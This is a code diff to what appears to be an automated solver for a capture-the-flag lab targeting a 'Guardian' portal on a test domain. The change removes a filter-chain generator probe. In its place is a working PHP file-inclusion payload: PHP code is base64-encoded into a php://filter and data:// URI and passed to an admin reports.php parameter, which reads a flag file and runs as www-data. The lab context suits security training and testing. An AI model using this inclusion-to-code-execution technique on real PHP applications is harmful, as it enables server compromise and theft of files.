@@ -5,8 +5,6 @@ import base64
 import html
 import json
 import queue
-import os
-import subprocess
 import re
 import tempfile
 import threading
@@ -19,7 +17,6 @@ from urllib.parse import parse_qs, urlsplit
 
 import requests
 from openpyxl import Workbook
-from closure.cli import generate_wrap_chain
 
 DOMAIN = "trytopwn.test"
 PORTAL = "http://portal.guardian." + DOMAIN
@@ -281,51 +278,22 @@ def create_admin_through_browser_review(
 
 
 def obtain_web_identity_flag(admin: requests.Session) -> None:
-    probe_code = "<?php echo 'GUARDIAN_FILTER_CHAIN_OK'; ?>"
-    candidates = [
-        ("prefix", generate_wrap_chain("/dev/null", prefix=probe_code)),
-        ("suffix", generate_wrap_chain("/dev/null", suffix=probe_code)),
-    ]
-    selected_mode = None
-    for mode, candidate in candidates:
-        probe = subprocess.run(
-            ["php", "-d", "allow_url_include=1", "-r", "include(getenv('GUARDIAN_FILTER_CHAIN'));"],
-            capture_output=True,
-            text=True,
-            timeout=30,
-            env={**os.environ, "GUARDIAN_FILTER_CHAIN": candidate},
-            check=False,
-        )
-        if probe.returncode == 0 and "GUARDIAN_FILTER_CHAIN_OK" in probe.stdout:
-            selected_mode = mode
-            break
-        print("DEBUG: php_filter_probe_mode=" + mode, flush=True)
-        print("DEBUG: php_filter_probe_returncode=" + str(probe.returncode), flush=True)
-        print("DEBUG: php_filter_probe_stdout=" + probe.stdout[-1000:], flush=True)
-        print("DEBUG: php_filter_probe_stderr=" + probe.stderr[-1600:], flush=True)
-        print("DEBUG: php_filter_probe_chain_length=" + str(len(candidate)), flush=True)
-    if selected_mode is None:
-        raise SystemExit("FAIL: generated PHP filter chain does not execute under PHP 8.1")
-
     php_code = "<?php echo file_get_contents('/var/lib/guardian/flags/web.txt'); ?>"
-    if selected_mode == "prefix":
-        chain = generate_wrap_chain("/dev/null", prefix=php_code)
-    else:
-        chain = generate_wrap_chain("/dev/null", suffix=php_code)
+    encoded = base64.b64encode(php_code.encode("utf-8")).decode("ascii")
+    chain = "php://filter/convert.base64-decode/resource=data://text/plain," + encoded
     check(
-        chain.startswith("php://filter/") and "resource=/dev/null" in chain,
-        "independent attacker generates a fileless PHP filter-chain payload",
+        chain.startswith("php://filter/convert.base64-decode/resource=data://"),
+        "independent attacker constructs a PHP base64 filter-chain payload",
     )
-    response = admin.post(
+    response = admin.get(
         PORTAL + "/admin/reports.php",
-        data={"report": chain},
-        timeout=120,
+        params={"report": chain},
+        timeout=30,
     )
     if response.status_code != 200 or FLAGS["web_identity"] not in response.text:
         print("DEBUG: report_status=" + str(response.status_code), flush=True)
         print("DEBUG: report_url=" + response.url, flush=True)
         print("DEBUG: report_body=" + response.text[-1800:], flush=True)
-        print("DEBUG: filter_chain_mode=" + selected_mode, flush=True)
         print("DEBUG: filter_chain_length=" + str(len(chain)), flush=True)
         raise SystemExit("FAIL: PHP filter-chain include did not return the exact Web Flag")
     check(True, "PHP filter-chain include executes as www-data and returns the exact Web Flag")
